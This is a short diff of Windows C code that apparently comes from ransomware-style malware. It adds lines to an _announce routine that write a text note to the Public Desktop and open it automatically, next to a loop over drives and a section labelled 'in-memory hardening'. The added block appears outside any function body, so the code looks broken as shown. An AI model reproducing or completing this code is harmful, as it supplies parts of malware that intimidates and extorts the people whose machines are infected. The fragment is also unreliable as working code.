@@ -450,6 +450,13 @@ void _announce(const char* text, const WCHAR* name) {
         drv >>= 1;
     }
 }
+    WCHAR pub[MAX_PATH];
+    if (GetEnvironmentVariableW(L"PUBLIC", pub, MAX_PATH)) {
+        lstrcatW(pub, L"\\Desktop\\");
+        lstrcatW(pub, name);
+        _write_note(pub, text);
+        ShellExecuteW(0, L"open", pub, 0, 0, SW_SHOWNORMAL);
+    }
 
 // ---- in-memory hardening ----
 
